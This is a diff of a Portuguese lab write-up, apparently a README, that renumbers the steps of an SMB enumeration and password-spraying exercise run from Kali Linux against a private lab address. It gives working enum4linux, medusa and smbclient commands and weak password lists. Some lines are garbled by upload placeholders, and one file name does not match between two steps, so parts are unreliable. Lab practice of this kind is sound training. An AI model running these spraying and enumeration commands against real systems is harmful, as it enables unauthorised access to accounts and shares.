@@ -92,20 +92,20 @@ Digite a senha quando solicitada. Anote os nomes dos compartilhamentos listados 
 
 Código: Kali Linux  Ataque Enumeração SMB e Password Spraying
 
-Passo 2: [Uploading enum4linux -a 192.168.56.102 | tee enum4_output.txt 1 Kali Linux  Conexão ao serviço.txt…]()
+Passo 1: [Uploading enum4linux -a 192.168.56.102 | tee enum4_output.txt 1 Kali Linux  Conexão ao serviço.txt…]()
 
-Passo 3: [Uploadin  less enum4_output_auth.txtg 2 Kali Linux  Abri o serviço.txt…]()
+Passo 2: [Uploadin  less enum4_output_auth.txtg 2 Kali Linux  Abri o serviço.txt…]()
 
-Passo 4: [Upecho -e "user\nmsfadmin\nservice" > smb_users.txt
+Passo 3: [Upecho -e "user\nmsfadmin\nservice" > smb_users.txt
 loading 3 Kali Linux  Criação das listas SMB.txt…]()
 
-Passo 5: [4 Kali Linux  Criação das senhas SMB.txt](https://github.com/user-attachments/files/35562174/4.Kali.Linux.Criacao.das.senhas.SMB.txt)
+Passo 4: [4 Kali Linux  Criação das senhas SMB.txt](https://github.com/user-attachments/files/35562174/4.Kali.Linux.Criacao.das.senhas.SMB.txt)
 echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
 
-Passo 6: medusa -h 192.168.56.102 -U smb_user.txt -P  senhas_spray.txt -M smbnt -t 2 -T 50
+Passo 5: medusa -h 192.168.56.102 -U smb_user.txt -P  senhas_spray.txt -M smbnt -t 2 -T 50
 [5  Kali Linux Medusa.txt](https://github.com/user-attachments/files/35562177/5.Kali.Linux.Medusa.txt)
 
-Passo 7: smbclient -L //192.168.56.102 -U msfadmin
+Passo 6: smbclient -L //192.168.56.102 -U msfadmin
 [6  Kali Linux Comando SMBClient.txt](https://github.com/user-attachments/files/35562178/6.Kali.Linux.Comando.SMBClient.txt)
 
 
